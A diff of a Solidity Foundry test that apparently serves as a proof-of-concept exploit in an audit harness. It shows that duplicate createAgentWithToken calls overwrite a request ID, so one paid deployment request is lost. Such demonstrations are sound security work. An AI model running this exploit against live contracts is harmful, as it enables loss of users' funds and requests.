@@ -1,62 +1,56 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_205_L00_r1 is ExhibitHarness {
-    address private victim = address(0xB0B);
-    address private attacker = address(0xA77);
-    uint256 private constant COST = 100 ether;
+    address internal victim;
+    bytes32 internal constant PID = bytes32(uint256(0x2723));
+    string internal constant PROPOSAL = "base64Proposal";
+    string internal constant URL1 = "https://server1";
+    string internal constant URL2 = "https://server2";
 
     function _setup() private {
+        victim = vm.addr(0xA11CE);
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
-
-        mockToken.mint(victim, COST * 2);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100);
+        mockToken.mint(victim, 1000);
         vm.prank(victim);
         mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _create(address user, string memory serverURL) private returns (bool ok, bytes32 reqId) {
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithToken(bytes32,string,address,string,address)",
-            projectId,
-            "base64Proposal",
-            address(0),
-            serverURL,
-            address(mockToken)
-        );
-
-        vm.prank(user);
-        (ok, ) = address(blueprint).call(data);
-        if (ok) {
-            reqId = blueprint.getLatestDeploymentRequestID(user);
-        }
-    }
-
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_specific_timing", 1);
-
         _setup();
-
         _victim(victim);
-        _attacker(attacker);
+        _attacker(address(0xBEEF));
         _protocol(address(blueprint));
         _measureToken(address(mockToken));
+        _impact("token_decimals", 18);
 
-        (bool ok1, bytes32 id1) = _create(victim, "url1");
-        assertTrue(ok1, "first create failed");
+        vm.prank(victim);
+        bytes32 req1 = blueprint.createAgentWithToken(PID, PROPOSAL, address(0), URL1, address(mockToken));
 
-        (bool ok2, bytes32 id2) = _create(victim, "url2");
-        assertTrue(ok2, "second create failed");
+        // Second request for same projectId/proposal, different serverURL, same tx/block.
+        vm.prank(victim);
+        (bool ok, bytes memory ret) = address(blueprint).call(
+            abi.encodeWithSelector(
+                blueprint.createAgentWithToken.selector, PID, PROPOSAL, address(0), URL2, address(mockToken)
+            )
+        );
+        assertTrue(ok, "second request did not succeed; overwrite not demonstrated");
+        bytes32 req2 = abi.decode(ret, (bytes32));
 
-        assertEq(id1, id2, "request ids differ");
+        // Harmful outcome: hardcoded index 0 makes the second request overwrite the first.
+        assertTrue(req2 == req1, "requestID not overwritten");
 
-        vm.prank(attacker);
-        bool accepted = blueprint.submitDeploymentRequest(projectId, id2);
-        assertTrue(accepted, "submit failed");
-
-        assertEq(mockToken.balanceOf(victim), 0, "victim did not pay twice");
+        // Only one of the two requests can be finalized; the other is lost.
+        address worker = address(0xCAFE);
+        vm.prank(worker);
+        blueprint.submitDeploymentRequest(PID, req1);
+        vm.prank(worker);
+        (bool ok2,) = address(blueprint).call(
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, PID, req2)
+        );
+        assertFalse(ok2, "both requests finalized");
     }
 }
